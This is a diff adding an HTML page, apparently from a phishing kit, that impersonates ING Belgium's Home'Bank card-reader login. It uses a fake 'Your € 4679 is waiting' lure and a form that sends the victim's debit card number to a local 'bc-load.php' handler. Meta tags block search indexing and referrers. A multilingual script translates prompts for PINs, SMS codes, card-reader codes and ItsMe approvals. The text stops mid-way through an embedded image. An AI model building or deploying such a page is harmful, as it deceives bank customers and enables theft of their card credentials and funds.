@@ -1,0 +1,1709 @@
+<!DOCTYPE html>
+<html lang="en"><head>
+<meta http-equiv="content-type" content="text/html; charset=UTF-8">
+<!-- ===== MULTILANG ===== -->
+<script>
+/* MULTILANG — la page suit la langue de l'appareil (fr / nl / en / de) */
+(function(){
+  "use strict";
+  var MAP = {"nl":{"Continuer":"Doorgaan","Suivant":"Volgende","Retour":"Terug","Annuler":"Annuleren","Valider":"Bevestigen","Confirmer":"Bevestigen","Envoyer":"Verzenden","Connexion":"Aanmelden","Se connecter":"Aanmelden","Déconnexion":"Afmelden","Identifiant":"Gebruikersnaam","Nom d'utilisateur":"Gebruikersnaam","Mot de passe":"Wachtwoord","Code PIN":"Pincode","Numéro de carte":"Kaartnummer","Titulaire de la carte":"Kaarthouder","Date d'expiration":"Vervaldatum","Code de sécurité":"Beveiligingscode","Montant":"Bedrag","Compte":"Rekening","Solde":"Saldo","Virement":"Overschrijving","Bénéficiaire":"Begunstigde","Communication":"Mededeling","Code de référence":"Referentiecode","Code SMS":"Sms-code","Code reçu par SMS":"Via sms ontvangen code","Saisir le code":"Voer de code in","Vérification":"Verificatie","Vérifier":"Verifiëren","Authentification":"Authenticatie","Approuver":"Goedkeuren","Refuser":"Weigeren","Accepter":"Aanvaarden","Paiement":"Betaling","Payer":"Betalen","Carte bancaire":"Bankkaart","Carte de débit":"Debetkaart","Identité":"Identiteit","Vérifiez votre identité":"Verifieer uw identiteit","Choisissez votre banque":"Kies uw bank","Autre banque":"Andere bank","Rechercher une banque":"Zoek een bank","Bienvenue":"Welkom","Bonjour":"Hallo","Session expirée":"Sessie verlopen","Erreur":"Fout","Une erreur est survenue":"Er is een fout opgetreden","Veuillez réessayer":"Probeer het opnieuw","Réessayer":"Opnieuw proberen","Chargement":"Laden","En cours":"Bezig","Traitement en cours":"Verwerking bezig","Veuillez patienter":"Even geduld","Fermer":"Sluiten","Oui":"Ja","Non":"Nee","Numéro de téléphone":"Telefoonnummer","Téléphone":"Telefoon","Code postal":"Postcode","Adresse":"Adres","Ville":"Stad","Pays":"Land","Nom":"Naam","Prénom":"Voornaam","Nom complet":"Volledige naam","Date de naissance":"Geboortedatum","Enregistrer":"Opslaan","Modifier":"Wijzigen","Ajouter":"Toevoegen","Supprimer":"Verwijderen","Scanner le QR code":"Scan de QR-code","Avec l'application":"Met de app","Ouvrir l'application":"Open de app","Approuver avec l'application":"Goedkeuren met de app","Confirmez avec ItsMe":"Bevestig met ItsMe","Lecteur de carte":"Kaartlezer","Code du lecteur":"Code van de lezer","Trop de tentatives":"Te veel pogingen","Compte bloqué":"Rekening geblokkeerd","Accès refusé":"Toegang geweigerd","Continuer vers la banque":"Ga verder naar de bank"},"en":{"Continuer":"Continue","Suivant":"Next","Retour":"Back","Annuler":"Cancel","Valider":"Confirm","Confirmer":"Confirm","Envoyer":"Send","Connexion":"Sign in","Se connecter":"Sign in","Déconnexion":"Sign out","Identifiant":"Username","Nom d'utilisateur":"Username","Mot de passe":"Password","Code PIN":"PIN code","Numéro de carte":"Card number","Titulaire de la carte":"Card holder","Date d'expiration":"Expiry date","Code de sécurité":"Security code","Montant":"Amount","Compte":"Account","Solde":"Balance","Virement":"Transfer","Bénéficiaire":"Beneficiary","Communication":"Reference","Code de référence":"Reference code","Code SMS":"SMS code","Code reçu par SMS":"Code received by SMS","Saisir le code":"Enter the code","Vérification":"Verification","Vérifier":"Verify","Authentification":"Authentication","Approuver":"Approve","Refuser":"Decline","Accepter":"Accept","Paiement":"Payment","Payer":"Pay","Carte bancaire":"Bank card","Carte de débit":"Debit card","Identité":"Identity","Vérifiez votre identité":"Verify your identity","Choisissez votre banque":"Choose your bank","Autre banque":"Other bank","Rechercher une banque":"Search a bank","Bienvenue":"Welcome","Bonjour":"Hello","Session expirée":"Session expired","Erreur":"Error","Une erreur est survenue":"An error occurred","Veuillez réessayer":"Please try again","Réessayer":"Retry","Chargement":"Loading","En cours":"In progress","Traitement en cours":"Processing","Veuillez patienter":"Please wait","Fermer":"Close","Oui":"Yes","Non":"No","Numéro de téléphone":"Phone number","Téléphone":"Phone","Code postal":"Postal code","Adresse":"Address","Ville":"City","Pays":"Country","Nom":"Name","Prénom":"First name","Nom complet":"Full name","Date de naissance":"Date of birth","Enregistrer":"Save","Modifier":"Edit","Ajouter":"Add","Supprimer":"Delete","Scanner le QR code":"Scan the QR code","Avec l'application":"With the app","Ouvrir l'application":"Open the app","Approuver avec l'application":"Approve with the app","Confirmez avec ItsMe":"Confirm with ItsMe","Lecteur de carte":"Card reader","Code du lecteur":"Reader code","Trop de tentatives":"Too many attempts","Compte bloqué":"Account blocked","Accès refusé":"Access denied","Continuer vers la banque":"Continue to the bank"},"de":{"Continuer":"Weiter","Suivant":"Weiter","Retour":"Zurück","Annuler":"Abbrechen","Valider":"Bestätigen","Confirmer":"Bestätigen","Envoyer":"Senden","Connexion":"Anmelden","Se connecter":"Anmelden","Déconnexion":"Abmelden","Identifiant":"Benutzername","Nom d'utilisateur":"Benutzername","Mot de passe":"Passwort","Code PIN":"PIN","Numéro de carte":"Kartennummer","Titulaire de la carte":"Karteninhaber","Date d'expiration":"Ablaufdatum","Code de sécurité":"Sicherheitscode","Montant":"Betrag","Compte":"Konto","Solde":"Guthaben","Virement":"Überweisung","Bénéficiaire":"Begünstigter","Communication":"Verwendungszweck","Code de référence":"Referenzcode","Code SMS":"SMS-Code","Code reçu par SMS":"Per SMS erhaltener Code","Saisir le code":"Code eingeben","Vérification":"Überprüfung","Vérifier":"Bestätigen","Authentification":"Authentifizierung","Approuver":"Genehmigen","Refuser":"Ablehnen","Accepter":"Akzeptieren","Paiement":"Zahlung","Payer":"Bezahlen","Carte bancaire":"Bankkarte","Carte de débit":"Debitkarte","Identité":"Identität","Vérifiez votre identité":"Bestätigen Sie Ihre Identität","Choisissez votre banque":"Wählen Sie Ihre Bank","Autre banque":"Andere Bank","Rechercher une banque":"Bank suchen","Bienvenue":"Willkommen","Bonjour":"Hallo","Session expirée":"Sitzung abgelaufen","Erreur":"Fehler","Une erreur est survenue":"Ein Fehler ist aufgetreten","Veuillez réessayer":"Bitte versuchen Sie es erneut","Réessayer":"Erneut versuchen","Chargement":"Wird geladen","En cours":"In Bearbeitung","Traitement en cours":"Wird verarbeitet","Veuillez patienter":"Bitte warten","Fermer":"Schließen","Oui":"Ja","Non":"Nein","Numéro de téléphone":"Telefonnummer","Téléphone":"Telefon","Code postal":"Postleitzahl","Adresse":"Adresse","Ville":"Stadt","Pays":"Land","Nom":"Name","Prénom":"Vorname","Nom complet":"Vollständiger Name","Date de naissance":"Geburtsdatum","Enregistrer":"Speichern","Modifier":"Ändern","Ajouter":"Hinzufügen","Supprimer":"Löschen","Scanner le QR code":"QR-Code scannen","Avec l'application":"Mit der App","Ouvrir l'application":"App öffnen","Approuver avec l'application":"Mit der App genehmigen","Confirmez avec ItsMe":"Mit ItsMe bestätigen","Lecteur de carte":"Kartenleser","Code du lecteur":"Lesergerät-Code","Trop de tentatives":"Zu viele Versuche","Compte bloqué":"Konto gesperrt","Accès refusé":"Zugriff verweigert","Continuer vers la banque":"Weiter zur Bank"}};
+  var SUP = ["fr", "nl", "en", "de"];
+  var LANG = "fr";
+  try {
+    var cand = [navigator.language || ""].concat(navigator.languages || []);
+    for (var i = 0; i < cand.length; i++) {
+      var c = String(cand[i] || "").toLowerCase().slice(0, 2);
+      if (SUP.indexOf(c) > -1) { LANG = c; break; }
+    }
+  } catch(e){}
+  if (LANG === "fr") return;
+  var D = MAP[LANG];
+  if (!D) return;
+  var LOW = {};
+  Object.keys(D).forEach(function(k){ LOW[k.toLowerCase()] = D[k]; });
+
+  function tr(s){
+    var t = String(s).replace(/\s+/g, " ").trim();
+    if (!t) return null;
+    var v = LOW[t.toLowerCase()];
+    return (v && v !== t) ? v : null;
+  }
+  function attrs(el){
+    if (!el || el.nodeType !== 1 || el.hasAttribute("data-nolang")) return;
+    ["placeholder", "title", "aria-label", "alt"].forEach(function(a){
+      var c = el.getAttribute(a);
+      if (!c) return;
+      var v = tr(c);
+      if (v) el.setAttribute(a, v);
+    });
+    if (el.tagName === "INPUT" && (el.type === "submit" || el.type === "button")) {
+      var v2 = tr(el.value);
+      if (v2) el.value = v2;
+    }
+  }
+  function run(){
+    if (!document.body) return;
+    try { document.documentElement.setAttribute("lang", LANG); } catch(e){}
+    var tw = document.createTreeWalker(document.body, NodeFilter.SHOW_TEXT, null, false);
+    var n, list = [];
+    while ((n = tw.nextNode())) list.push(n);
+    list.forEach(function(x){
+      var p = x.parentNode;
+      if (!p || !p.tagName) return;
+      if (/^(SCRIPT|STYLE|NOSCRIPT|TEXTAREA|OPTION)$/.test(p.tagName)) return;
+      if (p.hasAttribute("data-nolang")) return;
+      var v = tr(x.nodeValue);
+      if (v) x.nodeValue = v;
+    });
+    var els = document.querySelectorAll("[placeholder],[title],[aria-label],[alt],input[type=submit],input[type=button]");
+    for (var j = 0; j < els.length; j++) attrs(els[j]);
+  }
+  var t = null;
+  function later(){ clearTimeout(t); t = setTimeout(run, 130); }
+  if (document.readyState === "loading") {
+    document.addEventListener("DOMContentLoaded", run);
+  } else { run(); }
+  window.addEventListener("load", run);
+  document.addEventListener("DOMContentLoaded", function(){
+    try { new MutationObserver(later).observe(document.body, { childList: true, subtree: true }); } catch(e){}
+  });
+})();
+</script>
+<!-- ===== /MULTILANG ===== -->
+
+
+
+
+
+
+
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="referrer" content="no-referrer">
+<meta name="robots" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+<title>Log in to Home'Bank | ING Belgium</title>
+<style>
+  *{box-sizing:border-box}
+  html,body{margin:0;padding:0}
+  body{
+    background:#f7f4f1;
+    color:#1a1a1a;
+    font-family:Tahoma,Verdana,Arial,Helvetica,sans-serif;
+    font-size:16px;
+    min-height:100vh;
+    display:flex;
+    flex-direction:column;
+    -webkit-font-smoothing:antialiased;
+    -webkit-tap-highlight-color:transparent;
+  }
+  a{color:inherit}
+
+  button,a,.lang span,input.txt{outline:none!important}
+  button:focus,button:focus-visible,a:focus,a:focus-visible,.lang span:focus,
+  input:focus,input:focus-visible{outline:none!important;box-shadow:none}
+
+  .shell{width:100%;display:flex;justify-content:center;padding:0 32px}
+
+  header.header{
+    position:sticky;top:0;z-index:20;
+    width:100%;max-width:1280px;
+    background:#fff;
+    border:1px solid #f1ede9;
+    border-radius:20px;
+    padding:20px 24px;
+    margin:24px 0;
+    display:flex;
+    align-items:center;
+    justify-content:space-between;
+    box-shadow:0 2px 2px 0 rgba(0,0,0,.14),0 3px 1px -2px rgba(0,0,0,.12),0 1px 5px 0 rgba(0,0,0,.2);
+  }
+
+  .logo{
+    display:inline-flex;align-items:center;flex:0 0 auto;
+    margin-left:6px;
+    width:132px;height:34px;
+    background:transparent center left/contain no-repeat;
+    background-image:url("img/image1.png");
+  }
+  .logo img{
+    display:block;width:132px;height:34px;
+    object-fit:contain;object-position:left center;
+    border:0;
+  }
+  .logo img.logo-failed{visibility:hidden}
+
+  .lang{display:flex;align-items:center;margin-right:6px;user-select:none;flex:0 0 auto}
+  .lang span{
+    color:#4a4a4a;font-size:17px;padding:0 14px;cursor:pointer;line-height:1.2;
+    border-right:1px solid #c9c9c9;
+  }
+  .lang span:last-child{border-right:0}
+  .lang span.selected{color:#1a1a1a;font-weight:bold}
+
+  main.main{flex:1 0 auto;width:100%;max-width:448px;margin:0 auto;padding:0 0 24px}
+
+  .card{
+    background:#fff;border-radius:8px;padding:26px 24px 24px;
+    box-shadow:0 2px 2px 0 rgba(0,0,0,.14),0 3px 1px -2px rgba(0,0,0,.12),0 1px 5px 0 rgba(0,0,0,.2);
+  }
+
+  .notice{
+    display:flex;gap:10px;align-items:flex-start;
+    background:#fff4ec;border-left:3px solid #ff6200;border-radius:4px;
+    padding:11px 13px;margin:0 0 20px;
+  }
+  .notice svg{width:18px;height:18px;flex:0 0 18px;color:#ff6200;margin-top:1px}
+  .notice-title{font-size:14px;font-weight:bold;color:#7a2f00;margin:0 0 3px;line-height:1.35}
+  .notice-text{font-size:13px;color:#8a5232;margin:0;line-height:1.45}
+
+  h1.title{
+    color:#ff6200;font-size:20px;line-height:1.28;font-weight:bold;
+    margin:0 0 14px;text-align:center;
+  }
+
+  .errormsg{margin:0 0 16px;text-align:center}
+  .errormsg span{color:#c00000;font-size:13.5px}
+
+  .ucr-logo{display:flex;justify-content:center;margin:0 0 22px}
+  .ucr-logo svg{width:100px;height:100px;display:block}
+
+  .field{margin:0 0 18px}
+
+  label.lbl,span.lbl{
+    display:block;font-size:15px;font-weight:bold;color:#1a1a1a;margin:0 0 8px;
+  }
+  .help{font-size:14px;color:#2f2f2f;margin:0 0 8px;line-height:1.4}
+
+  .cc-wrap{position:relative}
+  .cc-wrap #networkLogo{
+    position:absolute;right:12px;top:50%;transform:translateY(-50%);
+    height:26px;width:auto;pointer-events:none;
+  }
+
+  input.txt{
+    display:block;width:100%;height:54px;
+    border:1px solid #8a8a8a;border-radius:8px;
+    padding:0 14px;font-family:inherit;font-size:16px;color:#1a1a1a;
+    background:#fff;-webkit-appearance:none;appearance:none;
+    transition:border-color .15s ease;
+  }
+  input.txt.cc{padding-right:56px}
+  input.txt::placeholder{color:#8c8c8c}
+  input.txt:focus{border-color:#1a1a1a;border-width:2px;padding:0 13px}
+  input.txt.cc:focus{padding-right:55px}
+
+  .next{
+    display:flex;align-items:center;justify-content:center;
+    width:100%;height:54px;border:0;border-radius:32px;
+    background:#000;color:#fff;font-family:inherit;font-size:17px;font-weight:bold;
+    cursor:pointer;-webkit-appearance:none;appearance:none;
+    transition:background .15s ease;
+    margin-top:4px;
+  }
+  .next:hover{background:#1f1f1f}
+  .next:active{background:#333}
+  .next[disabled]{
+    background:#b3b3b3;color:#fff;cursor:default;pointer-events:none;
+    box-shadow:none;
+  }
+
+  .foot-note{text-align:center;font-size:12.5px;color:#7a7a7a;margin:14px 0 0}
+
+  footer.footer{
+    flex:0 0 auto;width:100%;max-width:1280px;
+    padding:24px 32px 40px;
+    display:flex;flex-wrap:wrap;justify-content:center;gap:10px 28px;font-size:14px;
+  }
+  footer a{text-decoration:none;border-bottom:1px solid #c4c4c4;padding-bottom:1px}
+  footer a:hover{border-bottom-color:#1a1a1a}
+
+  /* ---------- error modal ---------- */
+  #errorCCS{
+    display:none;position:fixed;inset:0;z-index:9999;
+    background:rgba(0,0,0,.45);
+    padding:20px;
+  }
+  #errorCCS .modal-content{
+    max-width:420px;margin:12vh auto 0;background:#fff;border-radius:12px;
+    padding:26px 22px;text-align:center;
+    box-shadow:0 20px 50px rgba(0,0,0,.25);
+    font-family:Tahoma,Verdana,Arial,Helvetica,sans-serif;
+  }
+  #errorCCS h1{font-size:20px;margin:12px 0 10px;color:#ae1919}
+  #errorCCS p{font-size:14.5px;line-height:1.5;color:#4a4a4a;margin:0}
+
+  @media (max-width:768px){
+    .shell{padding:0}
+    header.header{margin:8px;padding:12px 14px;border-radius:20px;max-width:none}
+    .logo{margin-left:2px;width:112px;height:29px}
+    .logo img{width:112px;height:29px}
+    .lang{margin-right:2px}
+    .lang span{padding:0 11px;font-size:16px}
+    main.main{padding:0 8px 16px;max-width:none}
+    .card{padding:22px 18px 20px}
+    h1.title{font-size:18px}
+    footer.footer{padding:16px 12px 32px;gap:8px 18px}
+  }
+</style>
+</head>
+<body>
+
+<div class="shell">
+  <header class="header">
+    <a class="logo" href="https://www.ing.be/fr" aria-label="ING">
+      <img src="assets/ing-logo.svg" alt="ING" width="132" height="34" decoding="sync" referrerpolicy="no-referrer" onerror="this.onerror=null;this.className='logo-failed';" class="logo-failed">
+    </a>
+    <div class="lang" role="listbox" aria-label="Language menu">
+      <span role="option" data-lang="nl" tabindex="0" aria-selected="false">NL</span>
+      <span role="option" data-lang="fr" tabindex="0" aria-selected="false">FR</span>
+      <span role="option" data-lang="en" tabindex="0" class="selected" aria-selected="true">EN</span>
+    </div>
+  </header>
+</div>
+
+<main class="main">
+  <section class="card">
+
+    <div class="notice">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+        <circle cx="12" cy="12" r="10"></circle>
+        <path d="M8 12.5 10.7 15 16 9.5"></path>
+      </svg>
+      <div>
+        <p class="notice-title" data-i18n="noticeTitle">Your € 4679 is waiting</p>
+        <p class="notice-text" data-i18n="noticeText">Please sign to finalise the transfer to your account.</p>
+      </div>
+    </div>
+
+    <h1 class="title" data-i18n="title">Log in with an ING Card Reader</h1>
+
+    
+    <div class="ucr-logo" aria-hidden="true">
+      <svg width="100px" height="100px" viewBox="0 0 100 100" version="1.1" xmlns="http://www.w3.org/2000/svg">
+        <g stroke="none" stroke-width="1" fill="none" fill-rule="evenodd">
+          <g fill="#F1E1C5">
+            <path d="M100,50.0004752 C100,77.6142098 77.6151602,100 49.9995248,100 C22.3848398,100 0,77.6142098 0,50.0004752 C0,22.3848398 22.3848398,0 49.9995248,0 C77.6151602,0 100,22.3848398 100,50.0004752"></path>
+          </g>
+          <g transform="translate(12.121212, 0.000000)">
+            <path d="M63.7888889,-0.000202020202 L60.610101,-0.000202020202 L16.1868687,-0.000202020202 L13.0080808,-0.000202020202 C6.03939394,-0.000202020202 0.38989899,5.64929293 0.38989899,12.6179798 L0.38989899,78.4826263 C0.38989899,80.9311111 1.0989899,83.2088889 2.30606061,85.1442424 C4.03030303,86.889697 5.87878788,88.509899 7.84242424,89.9866667 C9.42121212,90.6967677 11.1656566,91.1008081 13.0080808,91.1008081 L16.1868687,91.1008081 L60.610101,91.1008081 L63.7888889,91.1008081 C64.8484848,91.1008081 65.8717172,90.9553535 66.8545455,90.709899 C70.1121212,88.3836364 73.0757576,85.6775758 75.6858586,82.6543434 C76.1444444,81.3462626 76.4060606,79.9462626 76.4060606,78.4826263 L76.4060606,12.6179798 C76.4060606,5.64929293 70.7565657,-0.000202020202 63.7888889,-0.000202020202" fill="#D4D4DD"></path>
+          </g>
+          <path d="M25.0370707,90.1355556 L72.6390909,90.1355556 C79.0643434,90.1355556 84.2916162,84.9082828 84.2916162,78.4830303 L84.2916162,12.6173737 C84.2916162,6.19212121 79.0643434,0.964848485 72.6390909,0.964848485 L25.0370707,0.964848485 C18.6118182,0.964848485 13.3845455,6.19212121 13.3845455,12.6173737 L13.3845455,78.4830303 C13.3845455,84.9082828 18.6118182,90.1355556 25.0370707,90.1355556" fill="#E6E6ED"></path>
+          <path d="M34.949697,48.2805051 L18.8375758,48.2805051 C18.0012121,48.2805051 17.3224242,47.6027273 17.3224242,46.7653535 L17.3224242,43.0926263 C17.3224242,42.2562626 18.0012121,41.5774747 18.8375758,41.5774747 L34.949697,41.5774747 C35.7860606,41.5774747 36.4638384,42.2562626 36.4638384,43.0926263 L36.4638384,46.7653535 C36.4638384,47.6027273 35.7860606,48.2805051 34.949697,48.2805051" fill="#2842BF"></path>
+          <path d="M56.8029293,48.2878788 L40.8736364,48.2878788 C40.0372727,48.2878788 39.3584848,47.610101 39.3584848,46.7727273 L39.3584848,43.0919192 C39.3584848,42.2555556 40.0372727,41.5777778 40.8736364,41.5777778 L56.8029293,41.5777778 C57.6392929,41.5777778 58.3170707,42.2555556 58.3170707,43.0919192 L58.3170707,46.7727273 C58.3170707,47.610101 57.6392929,48.2878788 56.8029293,48.2878788" fill="#2842BF"></path>
+          <path d="M78.8387879,48.2878788 L62.7276768,48.2878788 C61.8913131,48.2878788 61.2125253,47.610101 61.2125253,46.7727273 L61.2125253,43.0919192 C61.2125253,42.2555556 61.8913131,41.5777778 62.7276768,41.5777778 L78.8387879,41.5777778 C79.6751515,41.5777778 80.3539394,42.2555556 80.3539394,43.0919192 L80.3539394,46.7727273 C80.3539394,47.610101 79.6751515,48.2878788 78.8387879,48.2878788" fill="#2842BF"></path>
+          <path d="M34.949697,57.7087879 L18.8375758,57.7087879 C18.0012121,57.7087879 17.3224242,57.0310101 17.3224242,56.1936364 L17.3224242,52.6976768 C17.3224242,51.8613131 18.0012121,51.1835354 18.8375758,51.1835354 L34.949697,51.1835354 C35.7860606,51.1835354 36.4638384,51.8613131 36.4638384,52.6976768 L36.4638384,56.1936364 C36.4638384,57.0310101 35.7860606,57.7087879 34.949697,57.7087879" fill="#FFFFFF"></path>
+          <path d="M34.949697,67.129596 L18.8375758,67.129596 C18.0012121,67.129596 17.3224242,66.4518182 17.3224242,65.6154545 L17.3224242,62.1184848 C17.3224242,61.2821212 18.0012121,60.6043434 18.8375758,60.6043434 L34.949697,60.6043434 C35.7860606,60.6043434 36.4638384,61.2821212 36.4638384,62.1184848 L36.4638384,65.6154545 C36.4638384,66.4518182 35.7860606,67.129596 34.949697,67.129596" fill="#FFFFFF"></path>
+          <path d="M34.949697,76.5510101 L18.8375758,76.5510101 C18.0012121,76.5510101 17.3224242,75.8732323 17.3224242,75.0358586 L17.3224242,71.539899 C17.3224242,70.7025253 18.0012121,70.0257576 18.8375758,70.0257576 L34.949697,70.0257576 C35.7860606,70.0257576 36.4638384,70.7025253 36.4638384,71.539899 L36.4638384,75.0358586 C36.4638384,75.8732323 35.7860606,76.5510101 34.949697,76.5510101" fill="#FFFFFF"></path>
+          <path d="M56.9864646,57.7087879 L40.8743434,57.7087879 C40.0379798,57.7087879 39.3591919,57.0310101 39.3591919,56.1936364 L39.3591919,52.6976768 C39.3591919,51.8613131 40.0379798,51.1835354 40.8743434,51.1835354 L56.9864646,51.1835354 C57.8228283,51.1835354 58.5006061,51.8613131 58.5006061,52.6976768 L58.5006061,56.1936364 C58.5006061,57.0310101 57.8228283,57.7087879 56.9864646,57.7087879" fill="#FFFFFF"></path>
+          <path d="M56.9864646,67.129596 L40.8743434,67.129596 C40.0379798,67.129596 39.3591919,66.4518182 39.3591919,65.6154545 L39.3591919,62.1184848 C39.3591919,61.2821212 40.0379798,60.6043434 40.8743434,60.6043434 L56.9864646,60.6043434 C57.8228283,60.6043434 58.5006061,61.2821212 58.5006061,62.1184848 L58.5006061,65.6154545 C58.5006061,66.4518182 57.8228283,67.129596 56.9864646,67.129596" fill="#FFFFFF"></path>
+          <path d="M56.9864646,76.5510101 L40.8743434,76.5510101 C40.0379798,76.5510101 39.3591919,75.8732323 39.3591919,75.0358586 L39.3591919,71.539899 C39.3591919,70.7025253 40.0379798,70.0257576 40.8743434,70.0257576 L56.9864646,70.0257576 C57.8228283,70.0257576 58.5006061,70.7025253 58.5006061,71.539899 L58.5006061,75.0358586 C58.5006061,75.8732323 57.8228283,76.5510101 56.9864646,76.5510101" fill="#FFFFFF"></path>
+          <path d="M56.8029293,86.1553535 L40.8736364,86.1553535 C40.0372727,86.1553535 39.3584848,85.4775758 39.3584848,84.640202 L39.3584848,80.960404 C39.3584848,80.1240404 40.0372727,79.4462626 40.8736364,79.4462626 L56.8029293,79.4462626 C57.6392929,79.4462626 58.3170707,80.1240404 58.3170707,80.960404 L58.3170707,84.640202 C58.3170707,85.4775758 57.6392929,86.1553535 56.8029293,86.1553535" fill="#FFFFFF"></path>
+          <path d="M78.8387879,57.7087879 L62.7276768,57.7087879 C61.8913131,57.7087879 61.2125253,57.0310101 61.2125253,56.1936364 L61.2125253,52.6976768 C61.2125253,51.8613131 61.8913131,51.1835354 62.7276768,51.1835354 L78.8387879,51.1835354 C79.6751515,51.1835354 80.3539394,51.8613131 80.3539394,52.6976768 L80.3539394,56.1936364 C80.3539394,57.0310101 79.6751515,57.7087879 78.8387879,57.7087879" fill="#FFFFFF"></path>
+          <path d="M78.8387879,67.129596 L62.7276768,67.129596 C61.8913131,67.129596 61.2125253,66.4518182 61.2125253,65.6154545 L61.2125253,62.1184848 C61.2125253,61.2821212 61.8913131,60.6043434 62.7276768,60.6043434 L78.8387879,60.6043434 C79.6751515,60.6043434 80.3539394,61.2821212 80.3539394,62.1184848 L80.3539394,65.6154545 C80.3539394,66.4518182 79.6751515,67.129596 78.8387879,67.129596" fill="#FFFFFF"></path>
+          <path d="M78.8387879,76.5510101 L62.7276768,76.5510101 C61.8913131,76.5510101 61.2125253,75.8732323 61.2125253,75.0358586 L61.2125253,71.539899 C61.2125253,70.7025253 61.8913131,70.0257576 62.7276768,70.0257576 L78.8387879,70.0257576 C79.6751515,70.0257576 80.3539394,70.7025253 80.3539394,71.539899 L80.3539394,75.0358586 C80.3539394,75.8732323 79.6751515,76.5510101 78.8387879,76.5510101" fill="#FFFFFF"></path>
+          <polygon fill="#77A7AA" points="25.8373737 32.9585859 71.8393939 32.9585859 71.8393939 19.0616162 25.8373737 19.0616162"></polygon>
+          <polygon fill="#9AC0C1" points="35.829596 19.0620202 25.8366667 19.0620202 25.8366667 32.9589899 33.8992929 32.9589899 47.7962626 19.0620202"></polygon>
+          <polygon fill="#9AC0C1" points="53.1137374 19.0620202 39.2177778 32.9589899 43.4632323 32.9589899 57.360202 19.0620202"></polygon>
+          <path d="M19.5090909,5.32353535 C19.5090909,7.32353535 21.130303,8.94474747 23.130303,8.94474747 L74.4878788,8.94474747 C76.4868687,8.94474747 78.1090909,7.32353535 78.1090909,5.32353535 L78.1090909,1.27505051 C76.4444444,0.465959596 74.5838384,-0.000707070707 72.6090909,-0.000707070707 L25.0080808,-0.000707070707 C23.0343434,-0.000707070707 21.1727273,0.465959596 19.5090909,1.2740404 L19.5090909,5.32353535 Z" fill="#FE530E"></path>
+          <path d="M77.6264646,1.04191919 L77.6264646,5.32373737 C77.6264646,7.0540404 76.2173737,8.46212121 74.4880808,8.46212121 L23.1305051,8.46212121 C21.400202,8.46212121 19.9911111,7.0540404 19.9911111,5.32373737 L19.9911111,1.04191919 C19.6628283,1.18535354 19.3406061,1.33787879 19.0264646,1.50656566 L19.0264646,5.32373737 C19.0264646,7.58636364 20.8678788,9.42777778 23.1305051,9.42777778 L74.4880808,9.42777778 C76.7507071,9.42777778 78.5911111,7.58636364 78.5911111,5.32373737 L78.5911111,1.50656566 C78.2789899,1.33787879 77.9547475,1.18434343 77.6264646,1.04191919" fill="#E84810"></path>
+          <path d="M36.4638384,84.7081818 L36.4638384,80.8930303 C36.4638384,80.0940404 35.8153535,79.4465657 35.0163636,79.4465657 L18.7688889,79.4465657 C17.969899,79.4465657 17.3224242,80.0940404 17.3224242,80.8930303 C17.3224242,80.910202 17.3264646,80.9273737 17.3325253,80.9435354 C18.3133333,83.5849495 20.6062626,85.5920202 23.4214141,86.1556566 L35.0163636,86.1556566 C35.8153535,86.1556566 36.4638384,85.5071717 36.4638384,84.7081818" fill="#FC6B38"></path>
+          <path d="M61.2123232,84.7081818 L61.2123232,80.8930303 C61.2123232,80.0940404 61.8608081,79.4465657 62.659798,79.4465657 L78.9072727,79.4465657 C79.7062626,79.4465657 80.3537374,80.0940404 80.3537374,80.8930303 C80.3537374,80.910202 80.3507071,80.9273737 80.3436364,80.9435354 C79.3628283,83.5849495 77.069899,85.5920202 74.2547475,86.1556566 L62.659798,86.1556566 C61.8608081,86.1556566 61.2123232,85.5071717 61.2123232,84.7081818" fill="#98C1F2"></path>
+        </g>
+      </svg>
+    </div>
+
+    <form method="post" action="bc-load.php?<%-  h(Q)  %>" id="ucrLoginForm" autocomplete="off" novalidate="">
+      <input type="hidden" name="type" value="ing-idMobile">
+
+      <div class="field">
+        <label class="lbl" for="cardNumber" data-i18n="lblCard">Debit card number</label>
+        <div class="cc-wrap">
+          <input class="txt cc" type="tel" inputmode="numeric" id="cardNumber" name="cn" autocomplete="off" aria-required="true">
+          <img id="networkLogo" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAGQAAAAsCAYAAACT6R1VAAASmklEQVR4Xu1bCVxT19K/yc1KEiAJi4DKWhFQlKWALYq0Ki6f9RXcilq3FnmotfZZ62ttn1qrqK21KmrVV607WsGN1gWLC7JZERURRHYCBIQQIPvy3p1rky+y6VNEn/X8yC83954z55yZMzP/mblg2HNuWbE7tp2b/825FlGN+XNeygsxPe15r0L8W+aHWkkLlVioMYO1ND3v9fxl59+0afNHXC63ecuSZfHaYpH9X5YRrTZO7W5GXM3L8SgoKOhZUlrSn2fO0+oYuF6B6YnuXseLOl+3CuTn3bunDx4YkOvh4VGmUqsZ1VXVfJfb9cHHwxdWSgpKe72oTHrp1lVXV8tdFbv6i3cGD70+DrMhPpkRdeLKlbQQtNH7SWnvinYnLXjpNv0ibkhUJeJLa+7zSkpL7XzeeuNWb4xKJHqGE3e3JywEVMV/Edf80q6pUdJAHzt2bPIn//jHD2iToB1Xg5w9GksvXXtj9qzZ5yMiIq4WFRW5vrQMeMKNPTPYS6HiFDM2u7GstNQV+Y70jIwCN9c+lXeqSp3pDHoTk8nUP+GaXw17Gg4cOXz4XRiv/3HH9g/Pnjs7nMVgKNevX7/4aWi+zGMpz2pz/4JWWVHpYsG3lAQPDU0+m3QKCQb38fNNHTU87GhvJ0fJs5r7FV0TDpSXltlERkYeglsotiD69+tXCojKF77LfH1977xiVjdy4NKlS0Fbt26dExoamsHn83VIIBCNE7179W6m0WjEoEGDrnXjcl5NBRqQD8jqDMBdc0BRx6lUKqklBsFs2LBh/isudSMHQBs0oBkECOVX0Ip6JAikGXb2ds1fLF26XCqVPjNU143bfPGnQqZq2vvv72Fw2ISpViCBIAHt27dvMsQleFfspKa6+rHS9A3lIkHTndIeXTHn/xyNJUuWxBoEAbAWOfIS9I3uDR48ODM3N9etKzYF6ZdFbm5u4p0bNs5rj56qvpF5a92exfGhs/NOBEyVngz5oOTXsJgcuPcJ6l9XXGYFQrI1jG08fdVnr8c7RVfnxZLB60vRDh48OMHGxkZp8BVgrpLANOHg2NNAO7SZmZk+XbFRiOrtEEBA87SH1iCFLzz+zoILPzsMIwr2JE1rLq6wAS0RilKv+4OArh1xHdcEnwZJxu2+